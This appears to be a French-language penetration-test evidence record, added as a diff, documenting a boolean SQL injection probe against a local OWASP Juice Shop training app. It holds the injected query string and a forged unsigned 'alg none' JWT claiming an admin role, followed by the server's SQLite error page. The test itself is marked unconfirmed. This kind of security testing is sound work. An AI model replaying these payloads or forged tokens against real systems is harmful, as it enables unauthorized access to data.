@@ -1,0 +1,81 @@
+=== PREUVE T06 — injection booleenne vrai ===
+Date (UTC)   : 2026-12-02T18:43:54Z
+Cible        : http://127.0.0.1:3000
+Compte       : -
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A05:2025
+Observation  : q=apple' AND 1=1-- -> -1 résultats
+Verdict      : NON CONFIRMÉ
+
+--- REQUÊTE ---
+GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+1%3D1-- HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+
+--- RÉPONSE ---
+HTTP/1.1 500 Internal Server Error
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:43:54 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>Error: SQLITE_ERROR: incomplete input</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));
+  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);
+  background-repeat: no-repeat;
+  color: #555;
+  -webkit-font-smoothing: antialiased;
+}
+h1, h2 {
+  font-size: 22px;
+  color: #343434;
+}
+h1 em, h2 em {
+  padding: 0 5px;
+  font-weight: normal;
+}
+h1 {
+  font-size: 60px;
+}
+h2 {
+  margin-top: 10px;
+}
+ul li {
+  list-style: none;
+}
+#stacktrace {
+  margin-left: 60px;
+}
+</style>
+  </head>
+  <body>
+    <div id="wrapper">
+      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>
+      <h2><em>500</em> Error: SQLITE_ERROR: incomplete input</h2>
+      <ul id="stacktrace"></ul>
+    </div>
+  </body>
+</html>
+
